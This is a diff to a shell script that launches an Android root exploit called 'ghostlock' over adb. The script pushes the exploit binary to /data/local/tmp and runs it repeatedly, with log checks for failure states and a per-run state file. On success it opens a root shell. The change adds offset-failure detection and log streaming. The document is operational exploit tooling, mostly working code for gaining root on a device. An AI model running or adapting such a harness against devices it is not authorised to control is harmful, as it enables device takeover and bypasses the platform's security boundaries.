@@ -4,9 +4,10 @@ EXPLOIT_NAME64=ghostlock64
 EXPLOIT_NAMEC=ghostlock64c
 REMOTE_DIR=/data/local/tmp
 REMOTE=$REMOTE_DIR/$EXPLOIT_NAME
-LOG=$REMOTE_DIR/ghostlock.log
+LOG=$REMOTE_DIR/ghostlock.$$.log
+STATE=$REMOTE_DIR/.ghostlock_stampcred.$$
 IS_ROOTED="$REMOTE --client id"
-HAS_FAILED="grep -aqE 'reboot the device|did not solve|no profile|holding the reclaim|cannot open|cannot prepare|cannot fork|stamp methods tried' $LOG"
+HAS_FAILED="grep -aqE 'reboot the device|did not solve|no profile|holding the reclaim|cannot open|cannot prepare|cannot fork|stamp methods tried|no working offset' $LOG"
 IS_EXHAUSTED="grep -aqE 'stamp methods tried' $LOG"
 ROOT_SHELL="if command -v su >/dev/null 2>&1; then exec su; fi; exec $REMOTE --shell"
 DEFAULT_TRIES=16
@@ -198,6 +199,7 @@ if rooted; then
   exec "$ADB" shell -t "$ROOT_SHELL"
 fi
 
+say "streaming device log"
 i=0
 while [ "$i" -lt "$TRIES" ]; do
   i=$((i + 1))
@@ -219,7 +221,7 @@ while [ "$i" -lt "$TRIES" ]; do
   "$ADB" push "$BIN" "$REMOTE" >/dev/null 2>&1 || { bad "push failed"; continue; }
   "$ADB" shell "chmod 755 $REMOTE" >/dev/null 2>&1
 
-  "$ADB" shell "rm -f $LOG; (nohup $REMOTE --no-shell >$LOG 2>&1 &); sleep 1" >/dev/null 2>&1
+  "$ADB" shell "rm -f $LOG; (GHOSTLOCK_STAMPCRED_STATE=$STATE nohup $REMOTE --no-shell >$LOG 2>&1 &); sleep 1" >/dev/null 2>&1
   "$ADB" shell "sleep 1; tail -f -n +1 $LOG" 2>/dev/null &
   TAIL=$!
 
